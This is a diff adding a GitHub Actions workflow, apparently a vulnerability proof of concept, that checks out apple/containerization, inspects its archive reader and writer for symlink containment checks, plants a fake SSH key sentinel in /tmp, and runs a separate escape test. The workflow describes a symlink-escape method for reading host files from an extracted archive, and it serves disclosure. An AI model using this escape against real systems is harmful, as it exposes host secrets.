@@ -1,0 +1,110 @@
+name: PoC OE1104408021505 ArchiveReader Symlink Containment Bypass
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+
+jobs:
+  poc:
+    name: ArchiveReader Symlink Escape – macOS ARM64
+    runs-on: macos-15
+
+    steps:
+      - name: Checkout PoC repo
+        uses: actions/checkout@v4
+        with:
+          path: poc
+
+      - name: Checkout apple/containerization
+        uses: actions/checkout@v4
+        with:
+          repository: apple/containerization
+          ref: main
+          path: containerization
+
+      # ── L1 static evidence ───────────────────────────────────────────────
+      - name: L1-A Reader has NO containment guard on symlink target
+        run: |
+          echo "=== ArchiveReader.swift symlink case (lines ~365-390) ==="
+          grep -n "symbolicLink\|symlinkat\|\.link\|targetPath\|resolvedFull\|starts(with\|hasPrefix" \
+            containerization/Sources/ContainerizationArchive/ArchiveReader.swift || true
+          echo ""
+          echo "--- Extracting symlink case block ---"
+          awk '/case \.symbolicLink/,/^[[:space:]]*}/' \
+            containerization/Sources/ContainerizationArchive/ArchiveReader.swift | head -30
+
+      - name: L1-B Writer HAS guard but FilePath.appending breaks it
+        run: |
+          echo "=== ArchiveWriter.swift containment guard (lines ~220-235) ==="
+          grep -n "resolvedFull\|starts(with\|hasPrefix\|appending\|symbolicLink\|targetPath" \
+            containerization/Sources/ContainerizationArchive/ArchiveWriter.swift | head -30
+          echo ""
+          echo "--- Writer symlink guard block ---"
+          awk '/resolvedFull/,/throw/' \
+            containerization/Sources/ContainerizationArchive/ArchiveWriter.swift | head -20
+
+      - name: L1-C Asymmetry summary
+        run: |
+          reader_guard=$(grep -c "starts(with\|hasPrefix\|containment\|resolvedFull" \
+            containerization/Sources/ContainerizationArchive/ArchiveReader.swift 2>/dev/null || echo 0)
+          writer_guard=$(grep -c "starts(with\|hasPrefix\|resolvedFull" \
+            containerization/Sources/ContainerizationArchive/ArchiveWriter.swift 2>/dev/null || echo 0)
+          echo "Reader containment-check lines : $reader_guard"
+          echo "Writer containment-check lines : $writer_guard"
+          if [ "$reader_guard" -eq 0 ]; then
+            echo "[L1-PASS] Reader has ZERO containment checks — symlinkat called unconditionally"
+          else
+            echo "[L1-INFO] Reader has $reader_guard containment-related lines — inspect above"
+          fi
+
+      # ── Install Swift test ───────────────────────────────────────────────
+      - name: Install PoC Swift test
+        run: |
+          cp poc/Tests/ContainerizationOCITests/ArchiveSymlinkEscapeTest.swift \
+             containerization/Tests/ContainerizationOCITests/ArchiveSymlinkEscapeTest.swift
+
+      # ── Write host sentinel ──────────────────────────────────────────────
+      - name: Write host sentinel file
+        run: |
+          echo "HOST_SECRET: SSH_PRIVATE_KEY=AAAAB3NzaC1yc2EAAAA_PROOF_OF_READ_OE1104408021505" \
+            > /tmp/poc_host_secret.txt
+          echo "[poc] sentinel written: $(cat /tmp/poc_host_secret.txt)"
+
+      # ── Run PoC ──────────────────────────────────────────────────────────
+      - name: Run ArchiveSymlinkEscapeTest
+        run: |
+          cd containerization
+          swift test --filter ArchiveSymlinkEscapeTest 2>&1 | tee /tmp/poc_output.txt
+        continue-on-error: true
+
+      # ── Results ──────────────────────────────────────────────────────────
+      - name: Evaluate results
+        run: |
+          echo "===== PoC output ====="
+          cat /tmp/poc_output.txt
+
+          echo ""
+          echo "===== Verdict ====="
+
+          if grep -q "VULNERABILITY CONFIRMED\|HOST FILE READ VIA SYMLINK\|CONTAINMENT BROKEN" /tmp/poc_output.txt; then
+            echo "[RESULT] VULNERABILITY CONFIRMED — OE1104408021505"
+            echo "  ArchiveReader called symlinkat() with absolute target, host file read"
+          elif grep -q "Symlink escapes rootfs\|VULNERABILITY CONFIRMED" /tmp/poc_output.txt; then
+            echo "[RESULT] PARTIAL CONFIRMATION — Symlink escaped rootfs (sandbox blocked read)"
+          elif grep -q "ArchiveWriter guard bypassed" /tmp/poc_output.txt; then
+            echo "[RESULT] WRITER GUARD BYPASS CONFIRMED — FilePath.appending bug proven"
+          else
+            echo "[RESULT] Check output above — test may need API adjustment"
+          fi
+
+          if grep -q "ArchiveWriter guard bypassed\|ASYMMETRY PROOF" /tmp/poc_output.txt; then
+            echo "[RESULT] ASYMMETRY PROOF CONFIRMED — Writer guard broken, Reader guard absent"
+          fi
+
+      - name: Upload artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: poc-results-OE1104408021505
+          path: /tmp/poc_output.txt
